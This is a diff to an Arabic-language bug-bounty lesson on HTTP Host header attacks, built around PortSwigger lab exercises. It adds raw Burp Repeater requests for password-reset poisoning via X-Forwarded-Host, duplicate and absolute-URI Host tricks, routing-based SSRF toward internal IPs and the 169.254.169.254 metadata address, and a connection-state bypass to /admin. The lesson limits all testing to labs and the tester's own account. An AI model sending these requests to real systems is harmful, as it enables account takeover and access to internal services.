@@ -74,10 +74,46 @@ flowchart LR
 - **ممنوع:** إرسال روابط استعادة كلمة مرور ملوثة إلى بريد مستخدمين آخرين حقيقيين! يقتصر الاختبار 100% على بريدك التجريبي.
 - **تنبيه `Triage`:** انعكاس `Host` داخل استجابة عادية دون أي أثر (`Password Reset`, `Cache`, `SSRF`) يُغلق غالبًا `Informative`/`N/A`.
 
-## خطوات التطبيق العملية
+## خطوات التطبيق العملية وطلبات `HTTP` الخام (`LAB-011` — `PortSwigger`)
 
-1. أنجز الدروس التمهيدية لقسم `HTTP Host header attacks` على `PortSwigger Academy` (`LAB-011`).
-2. راجع كود `Python`/`JS` محلي وابحث عن `request.host` أو `url_for` وتأكد من وجود `SERVER_BASE_URL` و`ALLOWED_HOSTS`.
+1. **مصفوفة الفحص السريع لرأس `Host` في `Burp Repeater` (على حسابك التجريبي/المختبر فقط):**
+
+```http
+# 1) حقن X-Forwarded-Host أو Host بديل في طلب استعادة كلمة المرور:
+POST /forgot-password HTTP/1.1
+Host: lab.web-security-academy.net
+X-Forwarded-Host: canary.oastify.com
+Content-Type: application/x-www-form-urlencoded
+
+csrf=LAB_CSRF&username=wiener
+
+# 2) رأس Host مزدوج (عند اختلاف معالجة Front-End عن Back-End):
+GET / HTTP/1.1
+Host: lab.web-security-academy.net
+Host: canary.oastify.com
+
+# 3) صيغة Absolute-URI في سطر الطلب مع Host ملوث (RFC 9110):
+GET https://lab.web-security-academy.net/ HTTP/1.1
+Host: canary.oastify.com
+
+# 4) Routing-based SSRF عبر تغيير Host لـ IP داخلي/Collaborator:
+GET / HTTP/1.1
+Host: UNIQUE.oastify.com
+```
+
+*(تذكّر تعطيل خيار `Update Host header to match target` في `Repeater` أثناء هذه التجارب!)*
+
+2. **هجوم `Connection State Attack`:** بعض الخوادم الأمامية (`Front-End`) تفحص `Host` في **الطلب الأول فقط** على اتصال `HTTP/1.1 Keep-Alive` ثم تمرّر الطلب الثاني على نفس الاتصال دون إعادة تحقق! في `Burp Repeater` ضع طلبين في **`Tab Group`** واختر **`Send group in sequence (single connection)`**؛ الطلب الأول `GET /` بـ `Host` شرعي والثاني `GET /admin` بـ `Host: 192.168.0.1` أو `localhost`.
+3. **التموضع في الواقع عبر `Param Miner` وتقارير مفصح عنها:**
+   - شغّل `Param Miner → Guess headers` لاكتشاف رؤوس بديلة مثل `X-Host`, `X-Forwarded-Server`, `X-HTTP-Host-Override`, `Forwarded: host=...`.
+   - **تقارير `HackerOne` حقيقية لدراسة الأثر:** [Concrete CMS #226659](https://hackerone.com/reports/226659) (`Host Header Injection` → `Password Reset Poisoning`) · [U.S. DoD #1108874](https://hackerone.com/reports/1108874) (تلاعب بـ `Host` في استعادة كلمة المرور) · [Mavenlink #281575](https://hackerone.com/reports/281575) (`Password Reset` عبر رأس غير موثوق). لاحظ كيف يُثبت التقرير وصول البريد فعليًا **لحساب الباحث نفسه** مع ظهور النطاق المعدّل في رابط الـ `Reset`!
+4. **ملاحظة `Dangling Markup` / `Cache` / `Triage`:**
+   - إذا انعكس `Host` في `<a href="https://CANARY/...">` داخل صفحة مُخزَّنة في `CDN` (`X-Cache: hit`) فقد يتصعّد إلى **`Web Cache Poisoning`** (`LSN-034`).
+   - أمّا مجرد قبول `Host: evil.invalid` ثم إعادة توجيه `302` إلى نفسك دون أي `Reset` أو `Cache` أو `SSRF` فهو `Informative` بنسبة شبه كاملة. لا تراسل بريد ضحايا آخرين قط!
+5. **قائمة الصيّاد السريعة (`60-Second Checklist`) لرأس `Host`:**
+   - اختبر دائمًا **أربع طرق معًا** في `Repeater` (مع تعطيل `Update Host header`): `X-Forwarded-Host`, `Host` مزدوج, `Absolute-URI`, و`Connection State Attack`.
+   - ابحث عن أي **رسالة بريد إلكتروني تلقائية** (`Password Reset`, `Email Confirmation`, `Team Invite`, `Magic Link`): كثيرًا ما يصلح المطور `Reset Password` وينسى `Team Invite` أو `Magic Link`!
+   - عند اختبار `Routing-based SSRF`، جرّب `Host: 192.168.0.1` ثم نطاق `Collaborator` ثم `169.254.169.254` (فقط داخل بيئة المختبر أو ضمن ما يسمح به `ROE` في البرامج الحية).
 
 ## المختبر ورابطه وطريقة تشغيله
 
@@ -101,10 +137,10 @@ flowchart LR
 
 ## مصادر مرجعية محققة
 
-- `SRC-0001`: [RFC 9110 — HTTP Semantics](http://datatracker.ietf.org/doc/rfc9110).
+- `SRC-0001`: [RFC 9110 — HTTP Semantics](https://datatracker.ietf.org/doc/rfc9110).
 - `SRC-0025`: [OWASP ASVS 5.0.0](https://asvs.owasp.org/).
 - `SRC-0075`: [PortSwigger HTTP Host Header Attacks](https://portswigger.net/web-security/host-header).
 
 ## شرط الإتقان القابل للقياس
 
-تُعد متقنًا لهذا الدرس إذا استطعت: (1) تسمية 4 سياقات خطرة لرأس `Host`، (2) شرح لماذا يفشل تقييد `Host` إذا تُرك `X-Forwarded-Host` مفتوحًا، (3) تصميم إصلاح يجمع `SERVER_BASE_URL` و`ALLOWED_HOSTS` و`Trusted Proxies`، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
+تُعد متقنًا لهذا الدرس (`Hunting-First`) إذا استطعت: (1) حلّ مختبري **`Basic password reset poisoning`** و**`Routing-based SSRF`** أو **`Host header authentication bypass`** في [LAB-011](../../../02_labs/remote/LAB-011/brief.md) (`Solved`) مع حفظ طلب `HTTP` الخام (`Update Host header` مطفأ)، (2) تجربة `Connection State Attack` و`X-Forwarded-Host` و`Absolute-URI` كفرضيات قياسية، (3) كتابة تقرير موجز يثبت الأثر الفعلي على حسابك التجريبي فقط *(إصلاح `SERVER_BASE_URL` و`Trusted Proxies` إضافة اختيارية +1)*، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
